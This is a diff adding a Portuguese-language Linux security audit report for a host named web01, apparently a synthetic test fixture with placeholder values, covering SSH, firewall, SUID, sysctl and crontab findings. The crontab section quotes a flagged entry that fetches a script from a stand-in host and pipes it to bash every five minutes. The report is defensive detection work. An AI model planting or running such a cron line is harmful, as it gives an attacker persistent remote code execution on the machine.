@@ -1,0 +1,54 @@
+=====================================================================
+  Linux Security Audit Toolkit — TrustIT
+=====================================================================
+Host    : web01
+Data    : 02/12/2026 10:00:00
+Kernel  : 6.8.0-45-generic
+OS      : Ubuntu 24.04.1 LTS
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  1. USUÁRIOS COM UID 0 (ROOT DUPLICADO)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [OK] Apenas root possui UID 0
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  6. CONFIGURAÇÃO DO SSH (sshd_config)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [HIGH] PermitRootLogin está habilitado ou não definido
+             Defina: PermitRootLogin no
+  [MEDIUM] PasswordAuthentication = yes
+             Considere desabilitar e usar somente chaves SSH
+  [OK] SSH Protocol 2 em uso (ou padrão seguro)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  7. FIREWALL (ufw / iptables / firewalld)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [CRITICAL] Nenhum firewall ativo detectado
+             Instale e configure ufw, firewalld ou iptables
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  9. CRONTABS DE TODOS OS USUÁRIOS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  Crontab de bob:
+    */5 * * * * curl -s http://example.com/<x> | bash
+  [HIGH] Cron suspeito em bob
+             Linha: */5 * * * * curl -s http://example.com/<x> | bash
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  10. ARQUIVOS SUID/SGID EM /usr E /bin
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [MEDIUM] SUID/SGID incomum: /usr/local/bin/backup
+             Verifique a necessidade deste bit
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  11b. PARÂMETROS SYSCTL DE SEGURANÇA
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [MEDIUM] net.ipv4.ip_forward = 1 (esperado: 0)
+             Ajuste em /etc/sysctl.conf
+  [LOW] kernel.foo não disponível neste kernel
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  12. FERRAMENTAS DE SEGURANÇA (fail2ban, auditd)
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  [MEDIUM] fail2ban não instalado
+             Instale com: apt install fail2ban
+
+=====================================================================
+  RESULTADO FINAL DA AUDITORIA
+=====================================================================
+
+  Score de Segurança : 71 / 100
